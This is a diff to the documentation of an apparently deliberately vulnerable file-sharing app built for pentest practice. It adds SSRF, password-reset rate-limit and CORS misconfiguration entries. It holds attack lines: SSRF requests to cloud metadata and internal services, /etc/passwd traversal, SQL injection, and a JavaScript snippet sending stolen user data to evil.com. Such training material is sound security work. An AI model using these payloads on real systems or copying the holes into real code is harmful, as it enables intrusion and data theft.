@@ -140,7 +140,8 @@ This platform simulates a real-world file-sharing application with intentionally
 vulnerable-file-sharing/
 │
 ├── main.py                          # Application entry point
-│   └── Registers all routers, configures static files and templates
+│   ├── Registers all routers, configures static files and templates
+│   └── CORS configured to allow all origins (VULNERABLE)
 │
 ├── backend/
 │   ├── api/
@@ -150,6 +151,8 @@ vulnerable-file-sharing/
 │   │   │   ├── POST /api/auth/api-token/create
 │   │   │   ├── GET /api/auth/api-token/list
 │   │   │   ├── GET /api/auth/user-info/{id}
+│   │   │   ├── POST /api/auth/forgot-password   # Rate limit bypass (VULNERABLE)
+│   │   │   ├── POST /api/auth/reset-password    # No token validation (VULNERABLE)
 │   │   │   ├── hash_password()      # Uses MD5 (VULNERABLE)
 │   │   │   ├── create_token()       # Supports "none" algorithm (VULNERABLE)
 │   │   │   └── verify_token()       # No signature verification (VULNERABLE)
@@ -162,7 +165,8 @@ vulnerable-file-sharing/
 │   │   │   ├── DELETE /api/files/{id}
 │   │   │   ├── POST /api/files/{id}/share
 │   │   │   ├── GET /api/files/{id}/history
-│   │   │   └── GET /api/files/download/path     # Path traversal (VULNERABLE)
+│   │   │   ├── GET /api/files/download/path     # Path traversal (VULNERABLE)
+│   │   │   └── POST /api/files/fetch-from-url   # SSRF (VULNERABLE)
 │   │   │
 │   │   ├── comments.py              # Comment system endpoints
 │   │   │   ├── GET /api/comments/{file_id}
@@ -388,6 +392,82 @@ curl "http://localhost:5000/api/files/download/path?path=/etc/passwd"
 
 ---
 
+#### POST /api/files/fetch-from-url
+
+**Description:** Fetch a file from an external URL. Intended for importing remote files.
+
+**Request:**
+```bash
+curl -X POST "http://localhost:5000/api/files/fetch-from-url?url=http://internal-service:8080/admin" \
+  -H "Authorization: Bearer <token>"
+```
+
+**Vulnerability:** SSRF (Server-Side Request Forgery) - No URL validation allows access to internal services, cloud metadata endpoints (169.254.169.254), and internal network resources.
+
+**Attack Examples:**
+- Access AWS metadata: `?url=http://169.254.169.254/latest/meta-data/`
+- Scan internal ports: `?url=http://localhost:6379/` (Redis)
+- Access internal APIs: `?url=http://internal-api:8080/admin`
+
+---
+
+#### POST /api/auth/forgot-password
+
+**Description:** Request a password reset link.
+
+**Request:**
+```bash
+curl -X POST "http://localhost:5000/api/auth/forgot-password?username=admin"
+```
+
+**Response (User Exists):**
+```json
+{
+  "message": "Password reset link sent to email associated with 'admin'",
+  "reset_token": "a1b2c3d4e5f6...",
+  "email_hint": "adm***@example.com"
+}
+```
+
+**Response (User Not Found):**
+```json
+{
+  "message": "If user 'nonexistent' exists, a reset link will be sent",
+  "reset_token": null
+}
+```
+
+**Vulnerability:** Rate Limiting Bypass - No throttling allows:
+- Username enumeration (different responses for valid/invalid users)
+- Brute force attacks on usernames
+- Account harvesting at scale
+
+---
+
+### CORS Configuration (main.py)
+
+**Description:** Cross-Origin Resource Sharing is configured to allow requests from any origin.
+
+**Vulnerability:** CORS Misconfiguration - The application accepts requests from any domain with credentials:
+```python
+allow_origins=["*"]
+allow_credentials=True
+```
+
+**Attack Scenario:**
+A malicious website can make authenticated requests to the API and steal user data:
+```javascript
+// On attacker's website
+fetch('http://vulnerable-app.com/api/auth/user-info/1', {
+  credentials: 'include'
+}).then(r => r.json()).then(data => {
+  // Send stolen data to attacker
+  fetch('http://evil.com/steal?data=' + JSON.stringify(data));
+});
+```
+
+---
+
 ### Admin Endpoints (Hidden)
 
 The admin panel is not visible in the navigation by default. Pentesters must discover it through:
@@ -457,10 +537,12 @@ curl "http://localhost:5000/api/search/?query=' UNION SELECT id, username, passw
 | V18 | Information Disclosure | A01:2021 Access | MEDIUM | Multiple |
 | V19 | Audit Log Exposure | A01:2021 Access | HIGH | admin.py |
 | V20 | Missing CSRF Protection | A01:2021 Access | MEDIUM | All endpoints |
-| V21 | Missing Rate Limiting | A04:2021 Design | MEDIUM | All endpoints |
+| V21 | Rate Limiting Bypass | A04:2021 Design | HIGH | auth.py |
 | V22 | Sensitive Data in Frontend | A02:2021 Crypto | HIGH | app.js |
 | V23 | Client-side Auth Bypass | A07:2021 Auth | MEDIUM | app.js |
 | V24 | Hash-based File Enumeration | A01:2021 Access | LOW | search.py |
+| V25 | CORS Misconfiguration | A05:2021 Misconfig | HIGH | main.py |
+| V26 | SSRF (Server-Side Request Forgery) | A10:2021 SSRF | CRITICAL | files.py |
 
 ---
 
